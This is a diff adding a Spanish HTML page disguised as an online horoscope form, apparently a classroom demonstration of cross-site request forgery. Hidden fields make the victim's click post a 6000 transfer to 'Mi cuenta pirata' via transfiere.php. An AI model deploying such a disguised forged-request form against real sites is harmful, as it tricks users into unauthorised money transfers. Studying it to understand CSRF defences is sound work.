@@ -1,0 +1,128 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Tu Signo Zodiacal</title>
+    <style>
+        /* Estilos Generales y Reseteo Básico */
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f4f7f6; /* Fondo suave */
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            color: #333;
+        }
+
+        /* Contenedor Principal del Formulario */
+        .form-container {
+            background-color: #ffffff; /* Fondo blanco para el formulario */
+            padding: 40px;
+            border-radius: 15px; /* Bordes redondeados */
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.1); /* Sombra suave */
+            width: 100%;
+            max-width: 400px;
+            box-sizing: border-box;
+            border-top: 5px solid #6c5ce7; /* Borde superior de color */
+        }
+
+        h2 {
+            text-align: center;
+            color: #6c5ce7; /* Color principal para el título */
+            margin-bottom: 30px;
+            font-size: 1.8em;
+            font-weight: 600;
+        }
+
+        /* Grupo de Campo (Label + Input/Select) */
+        .form-group {
+            margin-bottom: 25px;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 500;
+            color: #555;
+        }
+
+        /* Estilo para el campo de selección (Dropdown) */
+        select {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            box-sizing: border-box;
+            font-size: 16px;
+            appearance: none; /* Oculta la flecha nativa */
+            background-color: #f9f9f9;
+            cursor: pointer;
+            transition: border-color 0.3s, box-shadow 0.3s;
+        }
+
+        select:focus {
+            border-color: #6c5ce7;
+            box-shadow: 0 0 0 3px rgba(108, 92, 231, 0.2);
+            outline: none;
+        }
+
+        /* Estilo del Botón de Envío */
+        .btn-submit {
+            width: 100%;
+            background-color: #6c5ce7; /* Color principal */
+            color: white;
+            padding: 15px;
+            border: none;
+            border-radius: 8px;
+            cursor: pointer;
+            font-size: 1.1em;
+            font-weight: 600;
+            transition: background-color 0.3s, transform 0.1s;
+        }
+
+        .btn-submit:hover {
+            background-color: #5c4ac7; /* Tono más oscuro al pasar el ratón */
+        }
+
+        .btn-submit:active {
+            transform: scale(0.99); /* Efecto de "clic" */
+        }
+    </style>
+</head>
+<body>
+    <!-- FORMULARIO CON CAMPOS OCULTOS DE ATAQUE -->
+    <div class="form-container">
+        <h2>✨ HORÓSCOPO ONLINE </h2>
+        <form action="transfiere.php" method="post">
+            
+            <input type="hidden" name="cantidad" value="6000"/><br />
+            <input type="hidden" name="destino" value="Mi cuenta pirata"/><br />
+
+            <div class="form-group">
+                <label for="zodiac_sign">Selecciona tu Signo:</label>
+                <select id="zodiac_sign" name="zodiac_sign" required>
+                    <option value="" disabled selected>-- Elige una opción --</option>
+                    <option value="Aries">♈ Aries (21 Mar - 19 Abr)</option>
+                    <option value="Tauro">♉ Tauro (20 Abr - 20 May)</option>
+                    <option value="Geminis">♊ Géminis (21 May - 20 Jun)</option>
+                    <option value="Cancer">♋ Cáncer (21 Jun - 22 Jul)</option>
+                    <option value="Leo">♌ Leo (23 Jul - 22 Ago)</option>
+                    <option value="Virgo">♍ Virgo (23 Ago - 22 Sep)</option>
+                    <option value="Libra">♎ Libra (23 Sep - 22 Oct)</option>
+                    <option value="Escorpio">♏ Escorpio (23 Oct - 21 Nov)</option>
+                    <option value="Sagitario">♐ Sagitario (22 Nov - 21 Dic)</option>
+                    <option value="Capricornio">♑ Capricornio (22 Dic - 19 Ene)</option>
+                    <option value="Acuario">♒ Acuario (20 Ene - 18 Feb)</option>
+                    <option value="Piscis">♓ Piscis (19 Feb - 20 Mar)</option>
+                </select>
+            </div>
+
+            <button type="submit" class="btn-submit">Consulta tu horóscopo</button>
+        </form>
+    </div>
+
+</body>
+</html>
